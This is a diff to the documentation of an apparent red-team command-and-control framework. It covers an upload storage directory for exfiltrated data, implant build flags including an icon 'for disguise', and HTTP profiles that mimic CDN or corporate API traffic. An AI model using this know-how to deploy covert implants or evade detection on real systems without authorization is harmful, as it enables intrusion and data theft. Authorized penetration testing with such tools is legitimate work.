@@ -208,6 +208,21 @@ logging:
 Activity logging records every session connection, command sent, and output received.
 Useful for writing reports after an engagement.
 
+A relative `logging.database` is resolved beside the config file, not the process
+working directory.
+
+### Step 6: Set the Upload Directory
+
+```yaml
+server:
+  storage_dir: "incoming"   # resolved next to the config file
+```
+
+Uploads from `client upload`, screenshots, and other capture modules land in this
+directory. A relative `storage_dir` is resolved beside the config file, the same
+rule as `logging.database`, so starting the server from another directory still
+writes evidence next to the config that named it.
+
 ---
 
 ## 6. Starting the Team Server
@@ -322,7 +337,7 @@ Arguments:
 
 | Flag              | Description                              | Default      |
 |-------------------|------------------------------------------|--------------|
-| `-f, --format`    | Output format: `exe`, `onefile`, `onedir`| `exe`        |
+| `-f, --format`    | Output format: `exe`, `onefile`, `onedir`| `payload.output_format` (else `exe`) |
 | `-o, --output`    | Output filename                          | `c2_client`  |
 | `-i, --icon`      | Path to icon file (for disguise)         | None         |
 | `-c, --config`    | Config file path                         | auto-detect  |
@@ -456,8 +471,9 @@ client upload /home/user/docs.zip # Upload file FROM implant TO server
 
 - **download**: The file must exist on the team server. It gets sent to the implant's
   current working directory.
-- **upload**: The file must exist on the implant. It gets saved to the `incoming/`
-  directory on the team server.
+- **upload**: The file must exist on the implant. It gets saved to
+  `server.storage_dir` on the team server (default `incoming/`), resolved beside
+  the config file.
 
 #### File Encryption
 
@@ -839,6 +855,9 @@ C2_PROFILE=jquery_cdn python run_server.py
    `http.default_response` covering unknown paths, so the reply matches the request
    profile instead of a bare status line
 
+The HTTP verb is fixed by the protocol (GET to poll and download, POST for
+output and cwd, PUT for upload). Profiles shape URIs and headers only.
+
 ### Built-in Profiles
 
 - **jquery_cdn** — Mimics cdnjs.cloudflare.com jQuery requests
@@ -857,7 +876,6 @@ http:
   request:
     uri_pattern: "/api/v3/healthcheck"
     uri_random_suffix: true
-    method: GET
     headers:
       User-Agent: "CorpApp/2.1"
       Accept: "application/json"
@@ -870,7 +888,6 @@ http:
 
   response:
     uri_pattern: "/api/v3/events"
-    method: POST
     headers:
       Content-Type: "application/json"
     post_key: "events"
@@ -878,19 +895,16 @@ http:
   file_request:
     uri_pattern: "/api/v3/assets"
     uri_random_suffix: true
-    method: GET
     headers:
       Accept: "*/*"
 
   file_upload:
     uri_pattern: "/api/v3/upload"
-    method: PUT
     headers:
       Content-Type: "application/octet-stream"
 
   cwd_response:
     uri_pattern: "/api/v3/status"
-    method: POST
     headers:
       Content-Type: "application/json"
     post_key: "status"
@@ -1044,7 +1058,8 @@ certificate signed by your CA is rejected if its fingerprint is not the one conf
 
 1. **Log everything** — Activity logging helps with report writing
 2. **Don't persist on production servers** — Unless specifically authorized
-3. **Clean up uploaded files** — The `incoming/` directory stores exfiltrated data
+3. **Clean up uploaded files** — `server.storage_dir` (default `incoming/` beside
+   the config file) stores exfiltrated data
 
 ### After the Engagement
 
